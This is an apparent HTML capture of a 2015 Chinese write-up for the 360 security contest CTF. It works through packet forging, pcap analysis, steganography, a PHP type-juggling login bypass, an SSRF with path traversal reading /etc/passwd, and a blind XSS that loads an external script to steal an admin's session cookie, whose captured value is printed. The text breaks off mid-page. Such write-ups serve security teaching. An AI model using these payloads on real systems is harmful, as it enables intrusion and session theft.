@@ -1,0 +1,997 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>第三届-360信息安全大赛 WriteUP</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>第三届-360信息安全大赛 WriteUP</h1>
+
+<div class="meta">
+
+作者：Jiava
+
+<br>
+
+发布时间：2015-06-11 20:43:46
+
+<br>
+
+浏览：9088
+
+&nbsp;&nbsp;
+
+评论：12
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">第三届-360信息安全大赛 WriteUP</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2015-06-11 20:43:46</span>
+<span class="meta_comments"><a href="articles-30246.html#comments">12</a></span>
+                        <span class="meta_author"><a href="members-profile-6697.html" title="Jiava" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Jiava</a></span>
+                        <span class="meta_eyes">9088</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">网络协议<br>
+<br>
+第一题<br>
+<br>
+下班后和公司约了妹子去了咖啡厅聊天，女朋友非要我在微博里个发位置信息。<br>
+<br>
+以下为曾经在工作中抓取的地点为“360大厦”Android手机的pcap数据包，内部含有“360大厦”的位置信息<br>
+<br>
+<br>
+<br>
+请伪造地点“360大厦”和“iphone 6 plus”手机，发送任意微博内容。<br>
+<br>
+用wireshark打开数据包，我们发现第7305个包是发送微博信息：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/150611194652117cbfe8690a57.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/150611194652117cbfe8690a57.png" class="size-full visible animated" width="480px"></a></div><br>
+我们在其中寻找360 大厦 的信息：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/15061119462bd8cd85a0a2653c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/15061119462bd8cd85a0a2653c.png" class="size-full visible animated" width="480px"></a></div><br>
+Poiid代表的是位置信息，我们记录下B2094753D56EA0FE419C<br>
+<br>
+我们继续看着个post包中的信息，发现：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506111947822fb1968f3796a8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506111947822fb1968f3796a8.png" class="size-full visible animated" width="480px"></a></div><br>
+C应该表示的是发送客户端的手机类型<br>
+<br>
+继续往下看：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506111947968b228cfce92e6e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506111947968b228cfce92e6e.png" class="size-full visible animated" width="480px"></a></div><br>
+现在可以确定是这个包无疑了，待会伪造的时候需要把content值修改了<br>
+<br>
+最后我们需要修改的地方是：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506111948da8eef50895b2728.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506111948da8eef50895b2728.png" class="size-full visible animated" width="480px"></a></div><br>
+Ua的值，这个值记录的是设备的型号。所以根据包中的信息，我们最后的数据包应为：<br>
+<br>
+“ua”改为 iPhone7,1__weibo__5.2.8__iphone__os8.3<br>
+<br>
+“poiid”改为 B2094753D56EA0FE419C<br>
+<br>
+“content”改为 苦逼，还在加班ing<br>
+<br>
+“c”改为 iphone<br>
+<br>
+在post包中添加：<br>
+<br>
+ua=iPhone7,1__weibo__5.2.8__iphone__os8.3&amp;poiid=B2094753D56EA0FE419C&amp;c=iphone<br>
+<br>
+最后用burpsuit抓包改包：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/150611194901e7c6de81dfe0fa.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/150611194901e7c6de81dfe0fa.png" class="size-full visible animated" width="480px"></a></div><br>
+得到flag:<br>
+<br>
+flag: 195b8ef7140a6a09aa4e207e20f6304c<br>
+<br>
+第二题<br>
+<br>
+请分析数据包并给出数据包中利用漏洞的CVE编号。（CVE编号即为过关密码，格式：CVE-XXXX-XXXX）<br>
+<br>
+用wireshark打开pcap包，找到http返回的数据包：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506111949289fadc00371140f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506111949289fadc00371140f.png" class="size-full visible animated" width="480px"></a></div><br>
+我们对其中js代码进行去混淆：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/150611195001f39f7054dd0612.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/150611195001f39f7054dd0612.png" class="size-full visible animated" width="480px"></a></div><br>
+用bwvbprt+cve作为关键字在google上搜索能得到正确的CVE编号：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506111950d657edb4d08fbb3e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506111950d657edb4d08fbb3e.png" class="size-full visible animated" width="480px"></a></div><br>
+最后的flag为：CVE-2008-2992<br>
+<br>
+第三题<br>
+<br>
+某时发现全国大面积网络中断故障，从运营商流量中抓到了大量同源样本。请分析出攻击最严重的服务器。<br>
+<br>
+我们用wireshark打开pcap包，发现都是DNS查询的数据包，查询的域名都是*. arkhamnetwork.org,这个原型其实是14年的DNS DDoS事件：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.cww.net.cn%2Ftech%2Fhtml%2F2014%2F12%2F12%2F201412121010478633.htm" target="_blank">http://www.cww.net.cn/tech/html/2014/12/12/201412121010478633.htm</a><br>
+<br>
+“向DNS的递归节点发起随机域名Flood，由于二级域名随机，且在递归服务器的缓存中并不存在，递归服务器需要不断的迭代去查询最终的结果，从而能进一步加剧了递归服务器的负载，造成服务器性能耗尽。”<br>
+<br>
+所以我们需要找到*. arkhamnetwork.org 的递归服务器即可，找出被访问次数最多的即被攻击最严重的。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506111951547d43dc8d9028ed.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506111951547d43dc8d9028ed.png" class="size-full visible animated" width="480px"></a></div><br>
+我们找到递归服务器 lara.ns.cloudflare.com 提交，获得flag：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/15061120428362c185aac616e0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/15061120428362c185aac616e0.png" class="size-full visible animated" width="354px"></a></div><br>
+<br>
+第四题<br>
+<br>
+用wireshark我们能够发现udId就是要找的移动设备国际身份码，题目要求找到相同虚拟身份的移动设备国际身份码，那么应该是不同的账号、身份码对应同一个密码，我们在linux下面使用：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/15061119542f82d02643ed62b2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/15061119542f82d02643ed62b2.png" class="size-full visible animated" width="480px"></a></div><br>
+在其中我们发现：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/15061119546782210879ff2d91.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/15061119546782210879ff2d91.png" class="size-full visible animated" width="480px"></a></div><br>
+353627055435880 和352315050191630 密码相同，都是a200847,最后正确的flag是：<br>
+<br>
+353627055435880<br>
+<br>
+第五题<br>
+<br>
+输入一串字符串（字符串即为通关密码），要求输出与之相对应的起止式异步串口通信协议的二进制字符流如文本框提示内容。<br>
+<br>
+说明：<br>
+<br>
+* 起始位电平为0，长度为1。<br>
+<br>
+* 字符由标准七位ascii码来表示，数据低位在前高位在后。<br>
+<br>
+* 校验位为奇校验或偶校验，默认为奇校验。<br>
+<br>
+* 停止位电平为1，长度为1或2，默认为1。<br>
+<br>
+00100001100011011010001001100001010001000001000110000101100001110110000111011000010011101000010001100110011010001000011001100001000101000100010011101000110110100110011010000101100000100001100101000100011101100000010001100011000100011000010000000110100100111010001101101001010001000101011010000101100001110110000110000100<br>
+<br>
+类似RS232，每10位一组，下标从0开始，第1-7位是ASCII，第8位是校验位，第9位是结束位，用python处理一下就能得到flag：<div id="code7"><pre><code>_author__="F4nt45i4-ZHG"<br>
+import struct<br>
+for i in range(1, 9):<br>
+&nbsp; &nbsp; with open('b' + str(i) + '.txt', 'wb') as w:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;with open('b.txt', 'r') as r:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;for l in r.readlines():<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; t = 0<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; a = 1<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; for j in range(1, 9):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if j != i:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if l[j] == '1':<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; t += a<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;a &lt;&lt;= 1<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; print(t)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; w.write(struct.pack('1B', t))</code></pre></div>其中b.txt中需要每10位一行，最后得到flag：<br>
+<br>
+B62ED4779D3BCE9634BE7DFC096E547C<br>
+<br>
+<br>
+WEB<br>
+<br>
+第一题<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506111956dc95fc4fcbff092f.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506111956dc95fc4fcbff092f.jpg" class="size-full visible animated" width="212px"></a></div><br>
+给了一个图片，我们用StegSolve打开，在文件的结尾发现：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/150611195869f59263fa851d52.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/150611195869f59263fa851d52.png" class="size-full visible animated" width="416px"></a></div><br>
+Where is the key?{ZW1lbS4uLiAvY3RmXzM2MF9mbGFn}.<br>
+<br>
+Base64解密得到：<br>
+<br>
+emem... /ctf_360_flag<br>
+<br>
+然后再结合图片上是个苹果，MAC的每个目录下都有.DS_Store的目录<br>
+<br>
+于是构造url <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fisg.campus.360.cn%2Fweb1%2Fctf_360_flag%2F.DS_Store" target="_blank">http://isg.campus.360.cn/web1/ctf_360_flag/.DS_Store</a><br>
+<br>
+访问可得到flag：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/15061119587112a000293f2aec.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/15061119587112a000293f2aec.png" class="size-full visible animated" width="480px"></a></div><br>
+第二题<br>
+<br>
+提示：请找回<a href="/cdn-cgi/l/email-protection#7e1f1a1317103e4d484e501d10"><span class="__cf_email__" data-cfemail="5031343d393e106366607e333e">[email&nbsp;protected]</span></a>的密码<br>
+<br>
+提示是程序员的坏习惯，可以找到check.php.swp文件，发现泄露的后端处理代码：<div id="code0"><pre><code class="php">&lt;?php<br>
+/***<br>
+此处为提示<br>
+$code=0000000000;<br>
+admin code 0<br>
+user code&nbsp;&nbsp;1<br>
+test code 2<br>
+***/<br>
+len_check($_GET['code'],10)<br>
+if(!empty($_GET['email']) &amp;&amp; !empty($_GET['code']))<br>
+{<br>
+&nbsp; &nbsp; if(!$db-&gt;count('admin',"email='{$_GET['email']}' AND code='{$_GET['code']}'"))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;die('error');<br>
+&nbsp; &nbsp; $_SESSION['email']= $_GET['email'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;..........<br>
+}<br>
+?&gt;</code></pre></div>用户点击获取验证码后，放到repeater里查看返回，发现是个1234567890987654321的19位数字，如果根据这个验证码并修改email为<a href="/cdn-cgi/l/email-protection#97f6f3fafef9d7a4a1a7b9f4f9"><span class="__cf_email__" data-cfemail="a0c1c4cdc9cee09396908ec3ce">[email&nbsp;protected]</span></a><br>
+<br>
+是获取不到任何信息的。根据上面代码的设计缺陷（code在mysql里是int型，在被带入查询时会被强制整形转换），攻击者可以伪造一个验证码000000000a，<br>
+<br>
+即可达到select count(*) from admin where email='<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="99f8fdf4f0f7d9aaafa9b7faf7">[email&nbsp;protected]</a>' and code='0'与select count(*) from admin where email='<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="3d5c595054537d0e0b0d135e53">[email&nbsp;protected]</a>' and code='0'<br>
+<br>
+相同的true返回，即可绕过后端处理的限制，获取到key。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/150611195943a5acfd31778910.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/150611195943a5acfd31778910.png" class="size-full visible animated" width="380px"></a></div><br>
+<br>
+第三题<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/15061120002287f95ef5190939.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/15061120002287f95ef5190939.jpg" class="size-full visible animated" width="480px"></a></div><br>
+我们用StegoSolve打开发现文件结尾有字符串：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112001c9c9b2663e5ace0c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112001c9c9b2663e5ace0c.png" class="size-full visible animated" width="416px"></a></div><br>
+--.&nbsp;&nbsp;..&nbsp;&nbsp;..-.&nbsp;&nbsp;---..&nbsp;&nbsp;----.&nbsp;&nbsp;.-&nbsp;&nbsp;;<br>
+<br>
+&lt;..--..&nbsp;&nbsp;.--.&nbsp;&nbsp;....&nbsp;&nbsp;.--.&nbsp; &nbsp;$.-&nbsp; &nbsp;= "-----&nbsp;&nbsp;.-.-.-&nbsp;&nbsp;.----&nbsp;&nbsp;";$-...&nbsp; &nbsp;= $_--.&nbsp;&nbsp;.&nbsp;&nbsp;-&nbsp;&nbsp;[.----.&nbsp;&nbsp;-...&nbsp;&nbsp;.----.&nbsp;&nbsp;];..&nbsp;&nbsp;..-.&nbsp;&nbsp;($-...&nbsp; &nbsp;-.-.--&nbsp;&nbsp;= .----.&nbsp;&nbsp;.----.&nbsp;&nbsp;){&nbsp; &nbsp; ..&nbsp;&nbsp;..-.&nbsp; &nbsp;(..&nbsp;&nbsp;...&nbsp;&nbsp;_.-&nbsp;&nbsp;.-.&nbsp;&nbsp;.-.&nbsp;&nbsp;.-&nbsp;&nbsp;-.--&nbsp;&nbsp;($-...&nbsp;&nbsp;)){&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;.&nbsp;&nbsp;-.-.&nbsp;&nbsp;....&nbsp;&nbsp;---&nbsp; &nbsp;"-.&nbsp;&nbsp;---&nbsp; &nbsp;-.-&nbsp;&nbsp;.&nbsp;&nbsp;-.--&nbsp;&nbsp;-.-.--&nbsp;&nbsp;";&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;.&nbsp;&nbsp;-..-&nbsp;&nbsp;..&nbsp;&nbsp;-&nbsp;&nbsp;;&nbsp; &nbsp; }.&nbsp;&nbsp;.-..&nbsp;&nbsp;...&nbsp;&nbsp;.&nbsp;&nbsp;..&nbsp;&nbsp;..-.&nbsp;&nbsp;(-.-.--&nbsp;&nbsp;..&nbsp;&nbsp;...&nbsp;&nbsp;_-.&nbsp;&nbsp;..-&nbsp;&nbsp;--&nbsp;&nbsp;.&nbsp;&nbsp;.-.&nbsp;&nbsp;..&nbsp;&nbsp;-.-.&nbsp;&nbsp;($-...&nbsp;&nbsp;)){&nbsp; &nbsp;&nbsp; &nbsp; $-.-.&nbsp; &nbsp;= (..&nbsp;&nbsp;-.&nbsp;&nbsp;-&nbsp;&nbsp;)(($.-&nbsp; &nbsp;+ $-...&nbsp;&nbsp;) * .----&nbsp;&nbsp;-----&nbsp;&nbsp;);&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;..&nbsp;&nbsp;..-.&nbsp; &nbsp;($-.-.&nbsp; &nbsp;== "---..&nbsp;&nbsp;" &amp;&amp; $-...&nbsp;&nbsp;[.----&nbsp;&nbsp;-----&nbsp;&nbsp;] == ..-.&nbsp;&nbsp;.-&nbsp;&nbsp;.-..&nbsp;&nbsp;...&nbsp;&nbsp;.&nbsp;&nbsp;){&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;.&nbsp;&nbsp;-.-.&nbsp;&nbsp;....&nbsp;&nbsp;---&nbsp; &nbsp;"..-.&nbsp;&nbsp;.-..&nbsp;&nbsp;.-&nbsp;&nbsp;--.&nbsp;&nbsp;";&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}.&nbsp;&nbsp;.-..&nbsp;&nbsp;...&nbsp;&nbsp;.&nbsp;&nbsp;{&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;.&nbsp;&nbsp;-.-.&nbsp;&nbsp;....&nbsp;&nbsp;---&nbsp; &nbsp;"-.&nbsp;&nbsp;---&nbsp; &nbsp;-.-&nbsp;&nbsp;.&nbsp;&nbsp;-.--&nbsp;&nbsp;-.-.--&nbsp;&nbsp;";&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;.&nbsp;&nbsp;-..-&nbsp;&nbsp;..&nbsp;&nbsp;-&nbsp;&nbsp;;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}&nbsp; &nbsp; }.&nbsp;&nbsp;.-..&nbsp;&nbsp;...&nbsp;&nbsp;.&nbsp;&nbsp;{&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;.&nbsp;&nbsp;-.-.&nbsp;&nbsp;....&nbsp;&nbsp;---&nbsp; &nbsp;"-.&nbsp;&nbsp;---&nbsp; &nbsp;-.-&nbsp;&nbsp;.&nbsp;&nbsp;-.--&nbsp;&nbsp;-.-.--&nbsp;&nbsp;";&nbsp; &nbsp; }}.&nbsp;&nbsp;.-..&nbsp;&nbsp;...&nbsp;&nbsp;.&nbsp;&nbsp;{&nbsp; &nbsp; .&nbsp;&nbsp;-.-.&nbsp;&nbsp;....&nbsp;&nbsp;---&nbsp; &nbsp;"-.&nbsp;&nbsp;---&nbsp; &nbsp;-.-&nbsp;&nbsp;.&nbsp;&nbsp;-.--&nbsp;&nbsp;-.-.--&nbsp;&nbsp;";}..--..&nbsp;&nbsp;&gt;<br>
+<br>
+提取出来，首先用莫尔斯码进行解密，得到：<br>
+<br>
+GIF89a;<div id="code1"><pre><code class="php">&lt;?php<br>
+&nbsp; &nbsp; $a= "0.1";<br>
+&nbsp; &nbsp; $b= $_GET['b'];<br>
+&nbsp; &nbsp; if($b! = '' )<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(is_array&nbsp;&nbsp;($b))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;echo "nokey!";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;exit;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;else if(!is_numeric ($b ))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$c&nbsp; &nbsp;= (int)(($a + $b&nbsp;&nbsp;) * 10 );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if&nbsp;&nbsp;($c&nbsp; &nbsp;== "8" &amp;&amp; $b&nbsp;&nbsp;[10 ] == false )<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; echo&nbsp; &nbsp;"flag ";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;else<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; echo&nbsp;&nbsp;"nokey ";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; exit&nbsp;&nbsp;;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;else {echo&nbsp;&nbsp;"nokey ";}<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; else {echo&nbsp;&nbsp;"no&nbsp;&nbsp;";}<br>
+?&gt;</code></pre></div>根据代码要求，输入querystring的b不能完全是数字，第11位为0，且和0.1相加再乘10取整后为8，构造b=0.71000000000000c<br>
+<br>
+以get方式提交，获得flag：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112002cec55175cedb9d58.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112002cec55175cedb9d58.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+第四题<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/15061120021ae2921e6f47bf6e.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/15061120021ae2921e6f47bf6e.jpg" class="size-full visible animated" width="241px"></a></div><br>
+访问链接，给了一张图片，我们用StegSolve打开，不出意外的在结尾发现了神秘字符：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/15061120027131e58ea55f3b41.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/15061120027131e58ea55f3b41.png" class="size-full visible animated" width="416px"></a></div><br>
+给了一个内网的地址，那么这题的考点应该是ssrf了。我们构造一下地址进行访问：<br>
+<br>
+/web4?keyword=http://10.0.1.254/read?f=../../../../../../../../../../etc/passwd<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/15061120033c64da5965d8ce7a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/15061120033c64da5965d8ce7a.png" class="size-full visible animated" width="480px"></a></div><br>
+可以看到能够读取，我们看到最后有nginx，我们访问一下nginx的配置文件：<br>
+<br>
+/web4?keyword=http://10.0.1.254/read?f=../../../../../../etc/nginx/nginx.conf<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/15061120037a4b0f294b01be3e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/15061120037a4b0f294b01be3e.png" class="size-full visible animated" width="480px"></a></div><br>
+可以看到：location = /secret/flag<br>
+<br>
+这个地方结合脑洞加上脑洞加上脑洞构造网址：<br>
+<br>
+/web4?keyword=http://10.0.1.254/read?f=../../../../../../X-Accel-Redirect:/ctf/360<br>
+<br>
+访问，成功获得flag（不要问我脑洞是什么，我也不知道，你们找出题人去吧）<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112004a7bf8c696dba90bd.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112004a7bf8c696dba90bd.png" class="size-full visible animated" width="480px"></a></div><br>
+（小编：出题人长这样，大家千万别打错。长得这么帅，大家可以考虑要不要打他的脸）<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112004f72efdc7c8f137db.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112004f72efdc7c8f137db.jpg" class="size-full visible animated" width="333px"></a></div><br>
+<br>
+第五题<br>
+<br>
+这题考察的是xss，首先利用后台会记录登陆记录进行盲打，插入<div id="code2"><pre><code class="javascript">&lt;script src=”你的js的位置”&gt;&lt;/script&gt;</code></pre></div>会收到管理员的cookies：<div id="code8"><pre><code>location : http://106.120.166.134/web5/admin<br>
+toplocation : http://106.120.166.134/web5/admin<br>
+cookie : PHPSESSID=ihh8f7hmb3a2ke1ab3g4kjacr6; BEEFHOOK=FpVUxuRn7MfVX3ZfGjB9n738QfOqnLqB05pFhBAfbCN8y0jPlcQQwHk91NF3sKUwjASXZCIXMxXfSt4p<br>
+opener :<br>
+HTTP_REFERER : http://106.120.166.134/web5/admin<br>
+HTTP_USER_AGENT : Mozilla/5.0 (Windows NT 6.1; WOW64; rv:38.0) Gecko/20100101 Firefox/38.0<br>
+REMOTE_ADDR : 218.30.116.4</code></pre></div>访问后台：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/15061120064fae8a685dd37d63.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/15061120064fae8a685dd37d63.png" class="size-full visible animated" width="480px"></a></div><br>
+后台做了限制，那么我们只能通过获取页面源码进行下一步了：<div id="code3"><pre><code class="xhtml">&lt;head&gt;<br>
+&lt;meta http-equiv="Content-Type" content="text/html; charset=utf-8"&gt;<br>
+&lt;title&gt;GeekGame2015%u9884%u9009%u8D5B%u9898%u76EE&lt;/title&gt;<br>
+&lt;meta name="viewport" content="width=device-width, initial-scale=1.0"&gt;<br>
+&lt;link rel="stylesheet" type="text/css" href="/css/bootstrap.min.css"&gt;<br>
+&lt;link rel="stylesheet" type="text/css" href="/css/main.css"&gt;<br>
+&lt;script type="text/javascript" src="/js/jquery.min.js"&gt;&lt;/script&gt;<br>
+&lt;/head&gt;<br>
+&lt;body&gt;<br>
+&lt;div class="container"&gt;<br>
+&nbsp; &nbsp; &lt;div class="question-container"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;div class="panel panel-default"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;div class="panel-body"&gt;&lt;script&gt;<br>
+&nbsp; &nbsp; window.alert = function(str) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return;<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; window.prompt = function(str) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return;<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; window.confirm = function(str) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return;<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; function refresh() {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;window.location.reload();<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; setTimeout('refresh()',2000);<br>
+&lt;/script&gt;<br>
+&lt;div class="alert alert-info"&gt;%u7BA1%u7406%u540E%u53F0&lt;/div&gt;<br>
+&lt;div class="register-container"&gt;<br>
+&nbsp; &nbsp; &lt;form action="/web5/adduser" method="post"&gt;<br>
